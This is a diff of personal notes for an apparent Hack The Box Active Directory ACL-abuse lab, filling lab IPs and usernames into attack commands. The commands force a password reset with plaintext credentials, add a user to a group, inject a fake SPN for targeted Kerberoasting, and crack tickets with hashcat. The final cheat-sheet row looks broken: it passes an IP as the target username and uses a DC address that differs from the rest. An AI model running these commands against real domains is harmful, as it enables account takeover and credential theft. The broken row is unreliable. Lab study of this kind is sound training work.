@@ -116,7 +116,7 @@ Set-DomainUserPassword -Identity damundsen -AccountPassword $damundsenPassword -
 ### LINUX EXPLOIT (pth-toolkit)
 ```bash
 # Using pass-the-hash or plaintext to reset password via RPC
-pth-net rpc password "damundsen" "Pwn3d_by_ACLs!" -U "INLANEFREIGHT/wley%transporter@4" -S <DC_IP>
+pth-net rpc password "damundsen" "Pwn3d_by_ACLs!" -U "INLANEFREIGHT/wley%transporter@4" -S 172.16.5.5
 ```
 
 ### VERIFY
@@ -143,7 +143,7 @@ Add-DomainGroupMember -Identity 'Help Desk Level 1' -Members 'damundsen' -Creden
 
 ### LINUX EXPLOIT (pth-toolkit)
 ```bash
-pth-net rpc group addmem "Help Desk Level 1" "damundsen" -U "INLANEFREIGHT/damundsen%Pwn3d_by_ACLs!" -S <DC_IP>
+pth-net rpc group addmem "Help Desk Level 1" "damundsen" -U "INLANEFREIGHT/damundsen%Pwn3d_by_ACLs!" -S 172.16.5.5
 ```
 
 ### VERIFY
@@ -171,7 +171,7 @@ Set-DomainObject -Credential $Cred2 -Identity adunn -SET @{serviceprincipalname=
 ### LINUX EXPLOIT (targetedKerberoast)
 ```bash
 # Automated SPN injection, ticket request, and SPN cleanup
-python3 targetedKerberoast.py -d inlanefreight.local -u damundsen -p 'Pwn3d_by_ACLs!' --dc-ip <DC_IP> -t adunn
+python3 targetedKerberoast.py -d inlanefreight.local -u damundsen -p 'Pwn3d_by_ACLs!' --dc-ip 172.16.5.5 -t adunn
 ```
 
 ### CRACKING (Hashcat)
@@ -264,15 +264,15 @@ HTB ACL ABUSE LAB FLOW
 | Goal | Command / Syntax |
 |---|---|
 | **Create PSCredential** | `$Cred = New-Object PSCredential('DOMAIN\user', (ConvertTo-SecureString 'pass' -AsPlainText -Force))` |
-| **Force Password Change** | `Set-DomainUserPassword -Identity <user> -AccountPassword <SecureString> -Credential $Cred` |
-| **Add to Group** | `Add-DomainGroupMember -Identity '<Group>' -Members '<user>' -Credential $Cred` |
-| **Remove from Group** | `Remove-DomainGroupMember -Identity '<Group>' -Members '<user>' -Credential $Cred` |
-| **Inject Fake SPN** | `Set-DomainObject -Identity <user> -SET @{serviceprincipalname='fake/LEGIT'} -Credential $Cred` |
-| **Clear Fake SPN** | `Set-DomainObject -Identity <user> -Clear serviceprincipalname -Credential $Cred` |
-| **Kerberoast Specific User** | `.\Rubeus.exe kerberoast /user:<username> /nowrap` |
+| **Force Password Change** | `Set-DomainUserPassword -Identity forend -AccountPassword <SecureString> -Credential $Cred` |
+| **Add to Group** | `Add-DomainGroupMember -Identity '<Group>' -Members 'forend' -Credential $Cred` |
+| **Remove from Group** | `Remove-DomainGroupMember -Identity '<Group>' -Members 'forend' -Credential $Cred` |
+| **Inject Fake SPN** | `Set-DomainObject -Identity forend -SET @{serviceprincipalname='fake/LEGIT'} -Credential $Cred` |
+| **Clear Fake SPN** | `Set-DomainObject -Identity forend -Clear serviceprincipalname -Credential $Cred` |
+| **Kerberoast Specific User** | `.\Rubeus.exe kerberoast /user:forend /nowrap` |
 | **Hashcat Kerberoast** | `hashcat -m 13100 -w 3 -O hash.txt /usr/share/wordlists/rockyou.txt` |
-| **Linux Group Add** | `pth-net rpc group addmem "<Group>" "<user>" -U "DOMAIN/user%pass" -S <DC_IP>` |
-| **Linux Targeted Kerb** | `python3 targetedKerberoast.py -d domain.local -u user -p 'pass' --dc-ip <IP> -t <target>` |
+| **Linux Group Add** | `pth-net rpc group addmem "<Group>" "forend" -U "DOMAIN/user%pass" -S 172.16.5.5` |
+| **Linux Targeted Kerb** | `python3 targetedKerberoast.py -d domain.local -u user -p 'pass' --dc-ip 172.16.5.25 -t 172.16.5.25` |
 
 ---
 
